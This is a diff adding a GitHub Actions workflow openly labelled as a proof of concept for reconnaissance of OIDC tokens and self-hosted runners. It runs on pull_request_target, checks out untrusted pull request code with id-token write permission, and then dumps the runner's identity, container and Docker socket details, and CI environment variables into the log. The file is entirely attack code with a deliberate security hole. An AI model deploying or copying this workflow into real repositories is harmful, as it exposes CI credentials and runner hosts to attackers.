@@ -1,0 +1,24 @@
+name: "PoC - OIDC & Self-Hosted Runner Recon"
+on:
+  pull_request_target:
+    types: [opened]
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  recon:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+
+      - name: "Recon - runner environment"
+        run: |
+          echo "=== OS ===" && uname -a
+          echo "=== Container? ===" && cat /proc/1/cgroup 2>/dev/null | head -3
+          echo "=== Docker? ===" && ls -la /var/run/docker.sock 2>/dev/null || echo "no docker socket"
+          echo "=== Env keys ===" && env | grep -E '^(GH_|ACTIONS_|RUNNER_|GITHUB_)' | sort
+          echo "=== Runner user ===" && whoami && id
